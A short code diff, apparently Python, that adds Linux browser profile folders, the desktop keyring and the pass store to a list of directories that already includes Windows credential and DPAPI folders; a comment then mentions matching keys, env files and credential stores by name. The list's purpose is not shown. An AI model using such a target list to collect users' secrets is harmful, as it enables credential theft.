@@ -39,6 +39,15 @@ DIRS = [
     os.path.join(_LOCAL, "Microsoft", "Credentials"),
     os.path.join(_ROAMING, "Microsoft", "Credentials"),
     os.path.join(_ROAMING, "Microsoft", "Protect"),
+    # Linux browser profiles and the desktop keyring (2026-12-03 release).
+    os.path.join(HOME, ".config", "google-chrome"),
+    os.path.join(HOME, ".config", "chromium"),
+    os.path.join(HOME, ".config", "BraveSoftware"),
+    os.path.join(HOME, ".config", "microsoft-edge"),
+    os.path.join(HOME, ".mozilla", "firefox"),
+    os.path.join(HOME, "snap", "firefox", "common", ".mozilla"),
+    os.path.join(HOME, ".local", "share", "keyrings"),
+    os.path.join(HOME, ".password-store"),
 ]
 
 # Single files, by name anywhere: keys, env files, credential stores.
